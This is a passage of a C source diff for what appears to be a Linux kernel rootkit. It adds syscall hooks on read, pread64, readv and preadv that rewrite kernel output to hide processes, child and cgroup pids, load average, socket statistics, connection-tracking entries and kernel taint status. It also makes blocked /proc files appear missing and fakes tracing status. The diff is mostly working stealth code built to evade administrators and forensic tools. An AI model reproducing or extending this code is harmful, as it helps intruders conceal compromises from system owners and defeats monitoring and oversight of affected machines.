+        if (orig_res <= 0)
+            return orig_res;
+        return rewrite_conntrack_count(user_buf, orig_res);
+    }
 
     if (is_trace_pipe_file(file)) {
         ftrace_disabled = is_ftrace_fake_disabled();
@@ -2855,6 +3006,13 @@ static notrace asmlinkage ssize_t hook_read_ia32(const struct pt_regs *regs) {
         filename = file->f_path.dentry->d_name.name;
 
     if (!should_filter_file(filename)) {
+        if (hidden_count > 0 && is_procfs_file(file)) {
+            orig_res = orig_read_ia32(regs);
+            fput(file);
+            if (orig_res <= 0)
+                return orig_res;
+            return filter_proc_json_tasks(user_buf, orig_res);
+        }
         fput(file);
         return orig_read_ia32(regs);
     }
@@ -2953,6 +3111,55 @@ static notrace asmlinkage ssize_t hook_pread64(const struct pt_regs *regs) {
             return orig_res;
         return filter_conntrack_output(user_buf, orig_res);
     }
+    if (is_proc_loadavg_file(file)) {
+        orig_res = orig_pread64(regs);
+        fput(file);
+        if (orig_res <= 0)
+            return orig_res;
+        return filter_loadavg_output(user_buf, orig_res);
+    }
+    if (is_proc_ns_last_pid_file(file)) {
+        orig_res = orig_pread64(regs);
+        fput(file);
+        if (orig_res <= 0)
+            return orig_res;
+        return filter_ns_last_pid_output(user_buf, orig_res);
+    }
+    if (is_proc_sockstat_file(file)) {
+        orig_res = orig_pread64(regs);
+        fput(file);
+        if (orig_res <= 0)
+            return orig_res;
+        return filter_sockstat_output(user_buf, orig_res);
+    }
+    if (is_proc_sockstat6_file(file)) {
+        orig_res = orig_pread64(regs);
+        fput(file);
+        if (orig_res <= 0)
+            return orig_res;
+        return filter_sockstat6_output(user_buf, orig_res);
+    }
+    if (is_cgroup_pid_file(file)) {
+        orig_res = orig_pread64(regs);
+        fput(file);
+        if (orig_res <= 0)
+            return orig_res;
+        return filter_cgroup_pids(user_buf, orig_res);
+    }
+    if (is_proc_children_file(file)) {
+        orig_res = orig_pread64(regs);
+        fput(file);
+        if (orig_res <= 0)
+            return orig_res;
+        return filter_proc_children_pids(user_buf, orig_res);
+    }
+    if (is_nf_conntrack_count_file(file)) {
+        orig_res = orig_pread64(regs);
+        fput(file);
+        if (orig_res <= 0)
+            return orig_res;
+        return rewrite_conntrack_count(user_buf, orig_res);
+    }
 
     filename = file->f_path.dentry ? file->f_path.dentry->d_name.name : NULL;
     /* v9.19: pread on /proc/sys/kernel/tainted must serve the same
@@ -2970,6 +3177,13 @@ static notrace asmlinkage ssize_t hook_pread64(const struct pt_regs *regs) {
         return orig_pread64(regs);
     }
     if (!should_filter_file(filename)) {
+        if (hidden_count > 0 && is_procfs_file(file)) {
+            orig_res = orig_pread64(regs);
+            fput(file);
+            if (orig_res <= 0)
+                return orig_res;
+            return filter_proc_json_tasks(user_buf, orig_res);
+        }
         fput(file);
         return orig_pread64(regs);
     }
@@ -3070,6 +3284,55 @@ static notrace asmlinkage ssize_t hook_pread64_ia32(const struct pt_regs *regs) 
             return orig_res;
         return filter_conntrack_output(user_buf, orig_res);
     }
+    if (is_proc_loadavg_file(file)) {
+        orig_res = orig_pread64_ia32(regs);
+        fput(file);
+        if (orig_res <= 0)
+            return orig_res;
+        return filter_loadavg_output(user_buf, orig_res);
+    }
+    if (is_proc_ns_last_pid_file(file)) {
+        orig_res = orig_pread64_ia32(regs);
+        fput(file);
+        if (orig_res <= 0)
+            return orig_res;
+        return filter_ns_last_pid_output(user_buf, orig_res);
+    }
+    if (is_proc_sockstat_file(file)) {
+        orig_res = orig_pread64_ia32(regs);
+        fput(file);
+        if (orig_res <= 0)
+            return orig_res;
+        return filter_sockstat_output(user_buf, orig_res);
+    }
+    if (is_proc_sockstat6_file(file)) {
+        orig_res = orig_pread64_ia32(regs);
+        fput(file);
+        if (orig_res <= 0)
+            return orig_res;
+        return filter_sockstat6_output(user_buf, orig_res);
+    }
+    if (is_cgroup_pid_file(file)) {
+        orig_res = orig_pread64_ia32(regs);
+        fput(file);
+        if (orig_res <= 0)
+            return orig_res;
+        return filter_cgroup_pids(user_buf, orig_res);
+    }
+    if (is_proc_children_file(file)) {
+        orig_res = orig_pread64_ia32(regs);
+        fput(file);
+        if (orig_res <= 0)
+            return orig_res;
+        return filter_proc_children_pids(user_buf, orig_res);
+    }
+    if (is_nf_conntrack_count_file(file)) {
+        orig_res = orig_pread64_ia32(regs);
+        fput(file);
+        if (orig_res <= 0)
+            return orig_res;
+        return rewrite_conntrack_count(user_buf, orig_res);
+    }
 
     filename = file->f_path.dentry ? file->f_path.dentry->d_name.name : NULL;
     /* v9.19: same taint synthesis as the x64 pread64 hook above. */
@@ -3085,6 +3348,13 @@ static notrace asmlinkage ssize_t hook_pread64_ia32(const struct pt_regs *regs) 
         return orig_pread64_ia32(regs);
     }
     if (!should_filter_file(filename)) {
+        if (hidden_count > 0 && is_procfs_file(file)) {
+            orig_res = orig_pread64_ia32(regs);
+            fput(file);
+            if (orig_res <= 0)
+                return orig_res;
+            return filter_proc_json_tasks(user_buf, orig_res);
+        }
         fput(file);
         return orig_pread64_ia32(regs);
     }
@@ -3157,7 +3427,7 @@ static notrace noinline asmlinkage ssize_t hook_preadv(const struct pt_regs *reg
     }
 
     filename = file->f_path.dentry ? file->f_path.dentry->d_name.name : NULL;
-    if (!should_filter_file(filename)) {
+    if (!nch_read_needs_filter(file, filename)) {
         fput(file);
         return orig_preadv(regs);
     }
@@ -3169,7 +3439,8 @@ static notrace noinline asmlinkage ssize_t hook_preadv(const struct pt_regs *reg
     }
 
     is_kmsg = is_kmsg_device(filename);
-    filtered = filter_iov_content(iov, regs->dx, orig_res, is_kmsg, false);
+    filtered = filter_iov_content(file, iov, regs->dx, orig_res, is_kmsg,
+                                  false, false);
     fput(file);
     return filtered;
 }
@@ -3223,7 +3494,7 @@ static notrace noinline asmlinkage ssize_t hook_preadv2(const struct pt_regs *re
     }
 
     filename = file->f_path.dentry ? file->f_path.dentry->d_name.name : NULL;
-    if (!should_filter_file(filename)) {
+    if (!nch_read_needs_filter(file, filename)) {
         fput(file);
         return orig_preadv2(regs);
     }
@@ -3235,7 +3506,8 @@ static notrace noinline asmlinkage ssize_t hook_preadv2(const struct pt_regs *re
     }
 
     is_kmsg = is_kmsg_device(filename);
-    filtered = filter_iov_content(iov, regs->dx, orig_res, is_kmsg, false);
+    filtered = filter_iov_content(file, iov, regs->dx, orig_res, is_kmsg,
+                                  false, false);
     fput(file);
     return filtered;
 }
@@ -3286,7 +3558,7 @@ static notrace noinline asmlinkage ssize_t hook_preadv_ia32(const struct pt_regs
     }
 
     filename = file->f_path.dentry ? file->f_path.dentry->d_name.name : NULL;
-    if (!should_filter_file(filename)) {
+    if (!nch_read_needs_filter(file, filename)) {
         fput(file);
         return orig_preadv_ia32(regs);
     }
@@ -3298,7 +3570,8 @@ static notrace noinline asmlinkage ssize_t hook_preadv_ia32(const struct pt_regs
     }
 
     is_kmsg = is_kmsg_device(filename);
-    filtered = filter_iov_content(iov, regs->dx, orig_res, is_kmsg, true);
+    filtered = filter_iov_content(file, iov, regs->dx, orig_res, is_kmsg,
+                                  true, false);
     fput(file);
     return filtered;
 }
@@ -3348,7 +3621,7 @@ static notrace noinline asmlinkage ssize_t hook_preadv2_ia32(const struct pt_reg
     }
 
     filename = file->f_path.dentry ? file->f_path.dentry->d_name.name : NULL;
-    if (!should_filter_file(filename)) {
+    if (!nch_read_needs_filter(file, filename)) {
         fput(file);
         return orig_preadv2_ia32(regs);
     }
@@ -3360,7 +3633,8 @@ static notrace noinline asmlinkage ssize_t hook_preadv2_ia32(const struct pt_reg
     }
 
     is_kmsg = is_kmsg_device(filename);
-    filtered = filter_iov_content(iov, regs->dx, orig_res, is_kmsg, true);
+    filtered = filter_iov_content(file, iov, regs->dx, orig_res, is_kmsg,
+                                  true, false);
     fput(file);
     return filtered;
 }
@@ -3413,7 +3687,7 @@ static notrace noinline asmlinkage ssize_t hook_readv(const struct pt_regs *regs
     }
 
     filename = file->f_path.dentry ? file->f_path.dentry->d_name.name : NULL;
-    if (!should_filter_file(filename)) {
+    if (!nch_read_needs_filter(file, filename)) {
         fput(file);
         return orig_readv(regs);
     }
@@ -3425,7 +3699,8 @@ static notrace noinline asmlinkage ssize_t hook_readv(const struct pt_regs *regs
     }
 
     is_kmsg = is_kmsg_device(filename);
-    filtered = filter_iov_content(iov, regs->dx, orig_res, is_kmsg, false);
+    filtered = filter_iov_content(file, iov, regs->dx, orig_res, is_kmsg,
+                                  false, false);
     fput(file);
     return filtered;
 }
@@ -3478,7 +3753,7 @@ static notrace noinline asmlinkage ssize_t hook_readv_ia32(const struct pt_regs 
     }
 
     filename = file->f_path.dentry ? file->f_path.dentry->d_name.name : NULL;
-    if (!should_filter_file(filename)) {
+    if (!nch_read_needs_filter(file, filename)) {
         fput(file);
         return orig_readv_ia32(regs);
     }
@@ -3490,7 +3765,8 @@ static notrace noinline asmlinkage ssize_t hook_readv_ia32(const struct pt_regs 
     }
 
     is_kmsg = is_kmsg_device(filename);
-    filtered = filter_iov_content(iov, regs->dx, orig_res, is_kmsg, true);
+    filtered = filter_iov_content(file, iov, regs->dx, orig_res, is_kmsg,
+                                  true, false);
     fput(file);
     return filtered;
 }
@@ -3683,6 +3959,12 @@ struct kret_read_data {
     size_t count;
 };
 
+struct kret_readv_data {
+    int fd;
+    struct iovec __user *iov;
+    unsigned long iovcnt;
+};
+
 static int kret_read_entry(struct kretprobe_instance *ri,
                             struct pt_regs *regs)
 {
@@ -3700,6 +3982,7 @@ static int kret_read_ret(struct kretprobe_instance *ri,
     struct kret_read_data *d = (struct kret_read_data *)ri->data;
     long ret = (long)regs->ax;
     struct file *file;
+    const char *filename;
     int err = 0;
     long new_len;
 
@@ -3709,6 +3992,13 @@ static int kret_read_ret(struct kretprobe_instance *ri,
     file = fget(d->fd);
     if (!file)
         return 0;
+
+    if (is_blocked_proc_file(file)) {
+        fput(file);
+        regs->ax = -ENOENT;
+        return 0;
+    }
+    filename = file->f_path.dentry ? file->f_path.dentry->d_name.name : NULL;
 
     if (is_nf_conntrack_file(file)) {
         new_len = filter_conntrack_output(d->buf, ret);
@@ -3766,7 +4056,8 @@ static int kret_read_ret(struct kretprobe_instance *ri,
             regs->ax = new_len;
         return 0;
     }
-    if (hidden_count > 0 && is_procfs_file(file)) {
+    if (hidden_count > 0 && is_procfs_file(file) &&
+        !should_filter_file(filename)) {
         new_len = filter_proc_json_tasks(d->buf, ret);
         fput(file);
         if (new_len >= 0 && new_len != ret)
@@ -3805,11 +4096,62 @@ static int kret_read_ret(struct kretprobe_instance *ri,
     return 0;
 }
 
+static int kret_readv_entry(struct kretprobe_instance *ri,
+                            struct pt_regs *regs)
+{
+    struct kret_readv_data *d = (struct kret_readv_data *)ri->data;
+
+    d->fd = (int)regs->di;
+    d->iov = (struct iovec __user *)regs->si;
+    d->iovcnt = (unsigned long)regs->dx;
+    return 0;
+}
+
+static int kret_readv_ret(struct kretprobe_instance *ri,
+                          struct pt_regs *regs)
+{
+    struct kret_readv_data *d = (struct kret_readv_data *)ri->data;
+    long ret = (long)regs->ax;
+    struct file *file;
+    const char *filename;
+    bool is_kmsg;
+    ssize_t new_len;
+
+    if (ret <= 0 || !d->iov || d->iovcnt == 0)
+        return 0;
+    file = fget(d->fd);
+    if (!file)
+        return 0;
+    if (is_blocked_proc_file(file)) {
+        fput(file);
+        regs->ax = -ENOENT;
+        return 0;
+    }
+    filename = file->f_path.dentry ? file->f_path.dentry->d_name.name : NULL;
+    if (!nch_read_needs_filter(file, filename)) {
+        fput(file);
+        return 0;
+    }
+    is_kmsg = is_kmsg_device(filename);
+    new_len = filter_iov_content(file, d->iov, d->iovcnt, (ssize_t)ret,
+                                 is_kmsg, false, true);
+    fput(file);
+    if (new_len >= 0 && new_len != ret)
+        regs->ax = new_len;
+    return 0;
+}
+
 static struct ftrace_hook hooks[] = {
     { .name = "tracing_set_tracer", .function = hook_tracing_set_tracer_kp,
       .original = NULL },
     KHOOK_KRET("__x64_sys_read", kret_read_entry, kret_read_ret,
                sizeof(struct kret_read_data)),
+    KHOOK_KRET("__x64_sys_pread64", kret_read_entry, kret_read_ret,
+               sizeof(struct kret_read_data)),
+    KHOOK_KRET("__x64_sys_readv", kret_readv_entry, kret_readv_ret,
+               sizeof(struct kret_readv_data)),
+    KHOOK_KRET("__x64_sys_preadv", kret_readv_entry, kret_readv_ret,
+               sizeof(struct kret_readv_data)),
 };
 #endif
 
